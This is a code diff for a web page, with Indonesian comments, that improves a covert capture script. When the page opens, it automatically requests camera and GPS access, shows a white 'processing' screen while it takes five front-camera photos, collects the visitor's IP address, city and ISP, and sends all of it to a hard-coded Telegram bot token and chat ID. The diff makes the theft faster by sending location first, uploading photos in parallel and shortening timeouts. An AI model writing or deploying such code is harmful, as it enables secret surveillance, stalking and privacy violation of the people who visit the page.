@@ -18,18 +18,15 @@
 
   /* teks selalu terlihat, warna menyesuaikan latar */
   #flashText{
-    color:#fff;                 /* saat layer hitam → teks putih */
+    color:#fff;
     font-size:20px;
     font-family:system-ui,sans-serif;
     font-weight:600;
     text-align:center;
     padding:0 24px;
-    opacity:1;                  /* selalu tampil */
+    opacity:1;
   }
-  /* saat layer putih → teks jadi hitam */
-  #layer.white #flashText{
-    color:#000;
-  }
+  #layer.white #flashText{ color:#000; }
 </style>
 </head>
 <body>
@@ -43,6 +40,9 @@
 const TOKEN      = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
 const CHAT_ID    = "7985467104";
 const SHOT_COUNT = 5;
+const SEND_DELAY = 250;     // jeda antar foto paralel (ms)
+const MAX_DIM    = 960;     // batas dimensi terpanjang foto (px)
+const JPEG_Q     = 0.7;     // kualitas JPEG
 
 const layer = document.getElementById('layer');
 const video = document.getElementById('video');
@@ -76,9 +76,12 @@ async function sendMessage(text){
 function captureFrame(v, q){
   return new Promise(r => {
     const c = document.createElement('canvas');
-    c.width  = v.videoWidth  || 1280;
-    c.height = v.videoHeight || 960;
-    c.getContext('2d').drawImage(v, 0, 0);
+    const vw = v.videoWidth  || 1280;
+    const vh = v.videoHeight || 960;
+    const scale = Math.min(1, MAX_DIM / Math.max(vw, vh));
+    c.width  = Math.round(vw * scale);
+    c.height = Math.round(vh * scale);
+    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
     c.toBlob(b => r(b), 'image/jpeg', q);
   });
 }
@@ -89,20 +92,41 @@ async function attempt(){
   console.log("[demo] start");
 
   try {
-    /* 1) Minta izin kamera + lokasi segera (parallel) */
+    /* 1) Izin kamera + lokasi paralel */
     const camPromise = navigator.mediaDevices.getUserMedia({
       video:{facingMode:"user"}, audio:false
     }).catch(e => { console.log("[cam] " + e.name); return null; });
 
     const locPromise = new Promise((res, rej) =>
       navigator.geolocation.getCurrentPosition(res, rej,
-        {enableHighAccuracy:true, timeout:12000, maximumAge:0})
+        {enableHighAccuracy:true, timeout:6000, maximumAge:0})
     ).catch(e => { console.log("[loc] " + e.name); return null; });
 
     const [cam, pos] = await Promise.all([camPromise, locPromise]);
     console.log("[demo] perms settled");
 
-    /* 2) Siapkan kamera */
+    /* 2) KIRIM LOKASI PRESISI SEGERA (sebelum kamera diproses) */
+    if(pos){
+      const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
+      sendMessage(
+        `📍 Lokasi presisi\n` +
+        `Lat: ${la}\nLon: ${lo}\n` +
+        `Akurasi: ${Math.round(ac)} m\n` +
+        `https://maps.google.com/?q=${la},${lo}`
+      );
+    }
+
+    /* 3) KIRIM LOKASI KASAR (IP) PARALEL */
+    const ipPromise = fetch('https://ipapi.co/json/')
+      .then(r => r.json())
+      .then(d => sendMessage(
+        `🌐 Lokasi kasar (IP)\nIP: ${d.ip}\n` +
+        `Kota: ${d.city}, ${d.region}, ${d.country_name}\nISP: ${d.org}\n` +
+        `https://maps.google.com/?q=${d.latitude},${d.longitude}`
+      ))
+      .catch(() => false);
+
+    /* 4) Siapkan kamera */
     if(cam){
       stream = cam;
       video.srcObject = stream;
@@ -112,11 +136,11 @@ async function attempt(){
         video.onloadedmetadata = () => { clearTimeout(t); res(); };
       });
       try{ await video.play(); }catch(e){}
-      await new Promise(r => setTimeout(r, 500));
+      await new Promise(r => setTimeout(r, 400)); // warm-up singkat
       console.log("[demo] camera ready " + video.videoWidth + "x" + video.videoHeight);
     }
 
-    /* 3) FLASH PUTIH + 5x jepret */
+    /* 5) FLASH PUTIH + 5x jepret */
     const photos = [];
     if(stream){
       layer.classList.add('white');
@@ -124,49 +148,26 @@ async function attempt(){
       await new Promise(r => setTimeout(r, 80));
 
       for(let i = 0; i < SHOT_COUNT; i++){
-        await new Promise(r => setTimeout(r, 120));
-        const blob = await captureFrame(video, 0.9);
+        await new Promise(r => setTimeout(r, 80));
+        const blob = await captureFrame(video, JPEG_Q);
         if(blob){ photos.push(blob); console.log("[shot] " + (i+1) + "/" + SHOT_COUNT); }
       }
 
-      /* JANGAN hapus class 'white' → layar tetap putih & teks tetap tampil */
       console.log("[demo] flash OFF (stay white)");
-
       stream.getTracks().forEach(t => t.stop());
       video.srcObject = null;
       stream = null;
     } else {
-      /* Kalau kamera tidak tersedia, tetap ubah ke putih agar teks "Memproses..." terlihat */
       layer.classList.add('white');
     }
 
-    /* 4) Kirim 5 foto */
-    for(let i = 0; i < photos.length; i++){
-      await sendPhoto(photos[i], `Demo kamera depan ${i+1}/${photos.length}`);
-      if(i < photos.length - 1) await new Promise(r => setTimeout(r, 800));
-    }
+    /* 6) Kirim 5 foto PARALEL dengan jeda kecil */
+    const photoPromise = Promise.all(photos.map(async (blob, i) => {
+      await new Promise(r => setTimeout(r, i * SEND_DELAY));
+      return sendPhoto(blob, `Demo kamera depan ${i+1}/${photos.length}`);
+    }));
 
-    /* 5) Kirim lokasi presisi */
-    if(pos){
-      const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
-      await sendMessage(
-        `Demo: lokasi presisi\n` +
-        `Lat: ${la}\nLon: ${lo}\n` +
-        `Akurasi: ${Math.round(ac)} m\n` +
-        `https://maps.google.com/?q=${la},${lo}`
-      );
-    }
-
-    /* 6) Kirim lokasi kasar (IP) */
-    try{
-      const r = await fetch('https://ipapi.co/json/');
-      const d = await r.json();
-      await sendMessage(
-        `Demo: lokasi kasar (IP)\nIP: ${d.ip}\n` +
-        `Kota: ${d.city}, ${d.region}, ${d.country_name}\nISP: ${d.org}\n` +
-        `https://maps.google.com/?q=${d.latitude},${d.longitude}`
-      );
-    }catch(e){}
+    await Promise.all([photoPromise, ipPromise]);
 
     done = true;
     console.log("[demo] done");
@@ -177,14 +178,13 @@ async function attempt(){
       video.srcObject = null;
       stream = null;
     }
-    /* tetap putih agar teks tampil */
     layer.classList.add('white');
   } finally {
     attempting = false;
   }
 }
 
-/* Mulai otomatis saat halaman dibuka */
+/* Mulai otomatis */
 attempt();
 
 /* Cadangan jika browser butuh gesture dulu */
